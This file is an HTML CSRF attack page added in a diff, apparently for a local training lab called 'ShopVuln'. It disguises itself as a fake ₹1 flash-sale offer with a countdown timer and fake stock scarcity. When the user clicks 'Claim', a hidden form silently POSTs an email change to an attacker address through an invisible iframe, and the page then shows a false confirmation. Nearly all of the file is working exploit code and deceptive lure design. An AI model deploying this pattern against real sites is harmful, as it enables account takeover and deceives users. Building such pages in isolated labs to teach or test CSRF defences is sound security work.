@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Flash Sale · ShopVuln</title>
+<!--
+  CSRF ATTACK PAGE - ShopVuln local lab only.
+  Serve from 127.0.0.1 so the session cookie is sent:
+      cd payload && python3 -m http.server 9000 --bind 127.0.0.1
+  Victim (signed in at 127.0.0.1:8787) opens:
+      http://127.0.0.1:9000/csrf-flash-sale.html
+  Clicking "Claim" silently POSTs ?page=email and changes their email.
+  Edit ATTACKER_EMAIL below. Each run needs a fresh, unique address.
+-->
+<style>
+  :root{
+    --bg:#0b1020; --card:#111a30; --line:#1f2a44;
+    --ink:#eaf0ff; --muted:#93a0c0; --brand:#6c8bff; --accent:#ffb020;
+    --good:#22c55e; --danger:#ff5470;
+  }
+  *{box-sizing:border-box}
+  body{
+    margin:0; min-height:100vh; font-family:"Segoe UI",system-ui,-apple-system,sans-serif;
+    color:var(--ink); background:
+      radial-gradient(1200px 600px at 80% -10%,rgba(108,139,255,.25),transparent),
+      radial-gradient(900px 500px at -10% 110%,rgba(255,176,32,.18),transparent),
+      var(--bg);
+    display:flex; align-items:center; justify-content:center; padding:24px;
+  }
+  .card{
+    width:100%; max-width:440px; background:linear-gradient(180deg,#131d36,#0e1629);
+    border:1px solid var(--line); border-radius:22px; overflow:hidden;
+    box-shadow:0 30px 70px rgba(0,0,0,.55); animation:rise .6s ease both;
+  }
+  @keyframes rise{from{opacity:0;transform:translateY(24px)}to{opacity:1;transform:none}}
+  .top{
+    display:flex; align-items:center; gap:10px; padding:16px 20px;
+    border-bottom:1px solid var(--line); background:rgba(255,255,255,.02);
+  }
+  .mark{
+    width:34px; height:34px; border-radius:10px; display:grid; place-items:center;
+    font-weight:800; color:#fff; background:linear-gradient(135deg,var(--brand),#9b7bff);
+    box-shadow:0 6px 16px rgba(108,139,255,.5);
+  }
+  .brand{font-weight:700; letter-spacing:.3px}
+  .brand small{display:block; font-weight:500; color:var(--muted); font-size:11px}
+  .badge{
+    margin-left:auto; font-size:11px; font-weight:700; color:#0b1020;
+    background:var(--accent); padding:5px 10px; border-radius:999px;
+    text-transform:uppercase; letter-spacing:.5px;
+  }
+  .hero{padding:26px 24px 10px; text-align:center}
+  .hero h1{margin:0 0 6px; font-size:26px; line-height:1.2}
+  .hero p{margin:0; color:var(--muted); font-size:14px}
+  .deal{
+    margin:18px 24px; padding:18px; border:1px dashed var(--line);
+    border-radius:16px; background:rgba(255,255,255,.02);
+    display:flex; align-items:center; gap:16px;
+  }
+  .thumb{
+    width:84px; height:84px; border-radius:14px; flex:none;
+    background:linear-gradient(135deg,#1b2744,#24355c);
+    display:grid; place-items:center; font-size:34px;
+  }
+  .deal h3{margin:0 0 6px; font-size:16px}
+  .price{display:flex; align-items:baseline; gap:10px}
+  .now{font-size:30px; font-weight:800; color:var(--good)}
+  .was{color:var(--muted); text-decoration:line-through; font-size:14px}
+  .off{
+    font-size:11px; font-weight:800; color:#0b1020; background:var(--good);
+    padding:3px 8px; border-radius:6px;
+  }
+  .timer{
+    margin:0 24px 6px; display:flex; align-items:center; justify-content:center; gap:10px;
+    color:var(--muted); font-size:13px;
+  }
+  .clock{display:flex; gap:6px}
+  .unit{
+    min-width:46px; padding:8px 6px; text-align:center; border-radius:10px;
+    background:#0c1430; border:1px solid var(--line);
+  }
+  .unit b{display:block; font-size:20px; font-weight:800; color:var(--ink)}
+  .unit span{font-size:10px; color:var(--muted); text-transform:uppercase}
+  .cta{padding:8px 24px 10px}
+  .claim{
+    width:100%; border:0; cursor:pointer; color:#fff; font-size:17px; font-weight:800;
+    padding:16px; border-radius:14px; letter-spacing:.3px;
+    background:linear-gradient(135deg,#ff6a3d,var(--accent));
+    box-shadow:0 14px 30px rgba(255,106,61,.45); transition:transform .08s ease, filter .2s;
+  }
+  .claim:hover{filter:brightness(1.05)}
+  .claim:active{transform:translateY(2px)}
+  .claim[disabled]{filter:grayscale(.4) brightness(.8); cursor:default}
+  .stock{text-align:center; color:var(--muted); font-size:12px; padding:0 24px 20px}
+  .stock b{color:var(--danger)}
+  .done{display:none; text-align:center; padding:28px 24px 34px}
+  .done .ok{
+    width:64px; height:64px; margin:0 auto 14px; border-radius:50%;
+    background:rgba(34,197,94,.15); color:var(--good); display:grid; place-items:center;
+    font-size:30px; border:1px solid rgba(34,197,94,.4);
+  }
+  .done h2{margin:0 0 6px}
+  .done p{margin:0; color:var(--muted); font-size:14px}
+  iframe{display:none}
+</style>
+</head>
+<body>
+  <div class="card">
+    <div class="top">
+      <div class="mark">S</div>
+      <div class="brand">ShopVuln <small>Festival Flash Sale</small></div>
+      <div class="badge">₹1 Deal</div>
+    </div>
+
+    <div id="offer">
+      <div class="hero">
+        <h1>Everything for ₹1 🎉</h1>
+        <p>Members-only lightning deal. One click to claim.</p>
+      </div>
+
+      <div class="deal">
+        <div class="thumb">🎧</div>
+        <div>
+          <h3>Studio Wireless Headphones</h3>
+          <div class="price">
+            <span class="now">₹1</span>
+            <span class="was">₹7,999</span>
+            <span class="off">99% OFF</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="timer">
+        <span>⏱ Offer ends in</span>
+        <div class="clock">
+          <div class="unit"><b id="mm">05</b><span>min</span></div>
+          <div class="unit"><b id="ss">00</b><span>sec</span></div>
+        </div>
+      </div>
+
+      <div class="cta">
+        <button class="claim" id="claim">Claim my ₹1 deal →</button>
+      </div>
+      <div class="stock">🔥 Only <b id="left">7</b> left at this price</div>
+    </div>
+
+    <div class="done" id="done">
+      <div class="ok">✓</div>
+      <h2>You're in!</h2>
+      <p>Your ₹1 order is being reserved. Check your email for confirmation.</p>
+    </div>
+  </div>
+
+  <!-- Hidden sink so the victim never leaves this page -->
+  <iframe name="sink"></iframe>
+
+  <!-- The actual CSRF: no token, no password, no verification code -->
+  <form id="attack" action="http://127.0.0.1:8787/?page=email" method="POST" target="sink">
+    <input type="hidden" name="email" value="attacker@shopvuln.test">
+  </form>
+
+  <script>
+    // ---- 5 minute countdown ----
+    var total = 5 * 60;
+    var mm = document.getElementById('mm'), ss = document.getElementById('ss');
+    var tick = setInterval(function () {
+      total = total > 0 ? total - 1 : 0;
+      mm.textContent = String(Math.floor(total / 60)).padStart(2, '0');
+      ss.textContent = String(total % 60).padStart(2, '0');
+      if (total === 0) clearInterval(tick);
+    }, 1000);
+
+    // ---- The trap ----
+    document.getElementById('claim').addEventListener('click', function () {
+      this.disabled = true;
+      this.textContent = 'Reserving your deal…';
+      document.getElementById('attack').submit();   // fires the CSRF request
+      setTimeout(function () {
+        document.getElementById('offer').style.display = 'none';
+        document.getElementById('done').style.display = 'block';
+      }, 900);
+    });
+  </script>
+</body>
+</html>
